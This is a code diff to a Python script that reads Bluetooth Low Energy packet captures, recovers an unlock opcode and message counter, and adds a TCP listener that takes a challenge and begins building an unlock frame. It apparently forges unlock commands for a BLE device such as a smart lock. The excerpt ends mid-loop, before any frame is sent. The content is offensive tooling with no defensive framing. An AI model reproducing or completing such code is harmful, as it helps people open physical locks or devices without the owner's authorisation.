@@ -1,4 +1,5 @@
 import zlib
+import socket
 from collections import defaultdict
 from scapy.all import rdpcap
 from scapy.layers.bluetooth4LE import BTLE
@@ -136,4 +137,29 @@ cmd_handle, unlock_opcode, start_counter = get_live_parameters(
     sessions, key, verified_crc_endian
 )
 
+# TCP SERVER LISTENING ON 9101
 
+server_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+server_sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+server_sock.bind(("0.0.0.0", 9101))
+server_sock.listen()
+
+current_counter = start_counter
+
+while True:
+    conn, addr = server_sock.accept()
+    
+    with conn, conn.makefile("r", encoding="utf-8") as reader:
+        notify = reader.readline()
+        notify.strip()
+        
+        if not notify:
+            continue
+        
+        tokens = notify.strip().split()
+        challenge = bytes.fromhex(tokens[2])
+        
+        unlock_frame = bytes([unlock_opcode]) + current_counter.to_bytes(2, "little") + challenge
+        
+        
+        
